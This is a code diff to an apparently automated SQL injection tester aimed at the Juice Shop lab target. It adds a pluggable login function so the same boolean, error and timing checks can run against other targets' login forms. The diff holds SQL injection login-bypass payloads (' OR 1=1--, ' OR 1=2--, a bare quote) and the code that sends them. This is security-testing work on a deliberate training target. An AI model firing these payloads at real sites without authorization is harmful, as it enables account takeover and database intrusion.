@@ -22,6 +22,16 @@ SQLite via Sequelize, which has no built-in sleep function, so there is no genui
 payload to sample on this particular lab target. `timing_sampler` is still real, injectable,
 and unit-tested (a fake sampler proves the wiring), ready for a target that does support a
 sleep payload.
+
+Login wiring (2026-12-24, unseen-target follow-up to docs/evidence/red/2026-12-24_unseen-
+target-dvwa.md): `run()` now accepts an optional `login` callable, the same pattern
+`session.py` already uses (its `login=_juice_login` parameter) -- a caller that knows a
+different target's login shape can supply its own `login(http, base_url, payload_email) ->
+HttpResult` and get the same boolean/timing oracle, unchanged, judging that target's real
+response instead. The default is still Juice Shop's own JSON `POST /rest/user/login`, wired
+in as `_juice_login_attempt` below, byte-for-byte the same request this module always sent.
+`judge_login` and `judge_login_error_based` -- the actual SQLi detection logic -- are not
+touched by this: only how the two responses they are given get produced is now pluggable.
 """
 
 from collections.abc import Callable
@@ -39,6 +49,10 @@ TRUE_PAYLOAD = "' OR 1=1--"
 FALSE_PAYLOAD = "' OR 1=2--"
 ERROR_PAYLOAD = "'"  # unterminated quote: a syntactically broken query, not a true/false condition
 
+# Attempts one login with the given (possibly injected) email value and returns the raw
+# response, for the boolean/error oracle to judge. Same pattern as session.py's `Login`.
+LoginAttempt = Callable[[HttpTool, str, str], HttpResult]
+
 # Best-effort, generic DB error markers (see module docstring's honest limitation).
 _DB_ERROR_MARKERS = (
     "sqlite_error", "sqlitedatabaseerror", "sequelizedatabaseerror", "syntax error",
@@ -48,6 +62,13 @@ _DB_ERROR_MARKERS = (
 
 def _login(email: str) -> dict[str, str]:
     return {"email": email, "password": "x"}
+
+
+def _juice_login_attempt(http: HttpTool, base_url: str, email: str) -> HttpResult:
+    """Default `login` for `run()`: Juice Shop's own JSON login API, unchanged from before
+    this parameter existed (same URL, same body, one POST)."""
+    url = base_url.rstrip("/") + LOGIN_PATH
+    return http.request("POST", url, json=_login(email))
 
 
 def _has_auth_token(result: HttpResult) -> object:
@@ -114,16 +135,23 @@ TimingSampler = Callable[[], tuple[list[float], list[float], float]]
 
 def run(
     http: HttpTool, *, base_url: str = JUICE_SHOP, timing_sampler: TimingSampler | None = None,
+    login: LoginAttempt = _juice_login_attempt,
 ) -> VerifiedFinding | None:
     """Live attempt against a target. Returns a finding only if the oracle verifies it.
 
     `timing_sampler`, if given, is called only after the boolean oracle already verified, and
     must return (baseline_ms, injected_ms, delay_ms) -- see the module docstring for why no
     default sampler is wired in for Juice Shop specifically.
+
+    `login`, if given, replaces only how the two attempts are made (e.g. a different login
+    form, a CSRF token, a setup step) -- the default is Juice Shop's own JSON API, unchanged.
+    `judge_login` still does the actual SQLi judging, on whatever response `login` returns.
     """
+    # `url` is only the candidate's reported target, always Juice Shop's own path by default;
+    # a caller passing a different `login` is pointing it at that other target's own login.
     url = base_url.rstrip("/") + LOGIN_PATH
-    true_result = http.request("POST", url, json=_login(TRUE_PAYLOAD))
-    false_result = http.request("POST", url, json=_login(FALSE_PAYLOAD))
+    true_result = login(http, base_url, TRUE_PAYLOAD)
+    false_result = login(http, base_url, FALSE_PAYLOAD)
     boolean_verdict, _ = judge_login(true_result, false_result)
     timing = timing_sampler() if timing_sampler is not None and boolean_verdict is Verdict.VERIFIED else None
     verdict, proof = judge_login(true_result, false_result, timing=timing)
